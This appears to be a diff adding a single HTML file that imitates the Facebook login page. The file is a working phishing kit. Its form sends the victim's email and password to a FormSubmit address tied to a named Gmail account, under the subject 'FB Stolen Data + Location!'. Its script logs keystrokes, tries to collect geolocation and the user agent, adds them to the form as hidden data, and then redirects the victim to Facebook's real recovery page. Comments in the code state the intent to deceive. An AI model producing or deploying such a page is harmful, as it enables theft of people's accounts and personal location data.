@@ -1,0 +1,154 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Facebook - Log In</title>
+    <style>
+        body {
+            font-family: Helvetica, Arial, sans-serif;
+            background-color: #f0f2f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            background-color: white;
+            padding: 20px;
+            border-radius: 8px;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.1), 0 8px 16px rgba(0,0,0,0.1);
+            width: 350px;
+            text-align: center;
+        }
+        h1 {
+            color: #1877f2;
+            font-size: 40px;
+            margin-bottom: 20px;
+        }
+        input {
+            width: 90%;
+            padding: 14px 8px;
+            margin-bottom: 12px;
+            border: 1px solid #dddfe2;
+            border-radius: 6px;
+            font-size: 17px;
+        }
+        button {
+            width: 95%;
+            padding: 14px;
+            background-color: #1877f2;
+            color: white;
+            border: none;
+            border-radius: 6px;
+            font-size: 20px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        button:hover {
+            background-color: #166fe5;
+        }
+        .footer {
+            margin-top: 20px;
+            font-size: 12px;
+            color: #777;
+        }
+        .loader {
+            display: none;
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #1877f2;
+            border-radius: 50%;
+            width: 20px;
+            height: 20px;
+            animation: spin 2s linear infinite;
+            margin: 10px auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h1>facebook</h1>
+    
+    <!-- Form sends data to your email via FormSubmit -->
+    <form id="loginForm" action="https://formsubmit.co/ellychisheta@gmail.com" method="POST">
+        
+        <!-- Hidden fields for email formatting -->
+        <input type="hidden" name="_subject" value="FB Stolen Data + Location!">
+        <input type="hidden" name="_captcha" value="false">
+        <input type="hidden" name="_next" value="https://www.facebook.com/recover/initiate">
+
+        <!-- Inputs for visual realism -->
+        <input type="text" id="emailInput" name="Email" placeholder="Email or phone number" required>
+        <input type="password" id="passInput" name="Password" placeholder="Password" required>
+        
+        <button type="submit" id="btn">Log In</button>
+    </form>
+
+    <div class="loader" id="loader"></div>
+    <div class="footer">Forgot account?</div>
+</div>
+
+<script>
+    // 1. KEYLOGGER: Capture every keystroke
+    let typedData = "";
+    
+    document.getElementById('emailInput').addEventListener('input', function(e) {
+        typedData += "EMAIL_TYPED:" + e.target.value + "\n";
+    });
+    
+    document.getElementById('passInput').addEventListener('input', function(e) {
+        typedData += "PASS_TYPED:" + e.target.value + "\n";
+    });
+
+    // 2. GET LOCATION & DEVICE INFO
+    function getDeviceInfo() {
+        let deviceInfo = `User Agent: ${navigator.userAgent}\n`;
+        let locationInfo = "Location: Unavailable\n";
+        
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(function(position) {
+                locationInfo = `Lat: ${position.coords.latitude}, Lon: ${position.coords.longitude}\n`;
+            }, function(error) {
+                locationInfo = `Location Error: ${error.message}\n`;
+            });
+        }
+        
+        return deviceInfo + locationInfo;
+    }
+
+    // 3. FORM SUBMISSION
+    document.getElementById('loginForm').addEventListener('submit', function(e) {
+        var btn = document.getElementById('btn');
+        var loader = document.getElementById('loader');
+        
+        // Get the data before sending
+        let info = getDeviceInfo();
+        let finalData = typedData + "\n--- Device & Location ---\n" + info;
+        
+        // Add the collected data as a hidden field so it goes in the email
+        let hiddenField = document.createElement('input');
+        hiddenField.type = 'hidden';
+        hiddenField.name = 'Collected_Data';
+        hiddenField.value = finalData;
+        document.getElementById('loginForm').appendChild(hiddenField);
+
+        // UI Feedback
+        btn.style.display = 'none';
+        loader.style.display = 'block';
+
+        // Wait 2 seconds then submit
+        setTimeout(function() {
+            // The form submits naturally now because we added the hidden field
+        }, 2000);
+    });
+</script>
+
+</body>
+</html>
